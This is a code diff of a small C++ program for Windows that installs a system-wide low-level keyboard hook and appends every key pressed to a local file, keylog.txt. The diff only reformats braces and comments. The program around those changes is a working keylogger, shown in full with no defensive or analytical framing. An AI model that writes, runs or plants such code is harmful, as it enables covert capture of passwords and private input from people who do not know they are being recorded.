@@ -2,7 +2,8 @@
 #include <fstream>
 #include <Windows.h>
 
-void logKeystroke(int key) {
+void logKeystroke(int key)
+{
     std::ofstream logfile;
     logfile.open("keylog.txt", std::ios::app);
 
@@ -24,18 +25,20 @@ void logKeystroke(int key) {
         logfile << ".";
     // Log alphabetic keys (A-Z) and numbers (0-9) as the character itself.
     else if (key >= 'A' && key <= 'Z')
-        logfile << char(key);  // Log the uppercase letter pressed.
+        logfile << char(key);
     else if (key >= '0' && key <= '9')
-        logfile << char(key);  // Log the number pressed.
-    else
-        logfile << "[" << key << "]";  // Log other keys using their virtual keycode.
+        logfile << char(key);
+    else// Log other keys using their virtual keycode.
+        logfile << "[" << key << "]"; 
 
     logfile.close();
 }
-LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
+LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
+{
 
-    if (nCode >= 0 && wParam == WM_KEYDOWN) {
-        KBDLLHOOKSTRUCT* pKeyboard = (KBDLLHOOKSTRUCT*)lParam;
+    if (nCode >= 0 && wParam == WM_KEYDOWN)
+    {
+        KBDLLHOOKSTRUCT *pKeyboard = (KBDLLHOOKSTRUCT *)lParam;
         int key = pKeyboard->vkCode;
         logKeystroke(key);
     }
@@ -43,11 +46,13 @@ LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     return CallNextHookEx(NULL, nCode, wParam, lParam);
 }
 
-int main() {
+int main()
+{
     HHOOK keyboardHook = SetWindowsHookEx(WH_KEYBOARD_LL, KeyboardProc, NULL, 0);
     MSG msg;
 
-    while (GetMessage(&msg, NULL, 0, 0) > 0) {
+    while (GetMessage(&msg, NULL, 0, 0) > 0)
+    {
         TranslateMessage(&msg);
         DispatchMessage(&msg);
     }
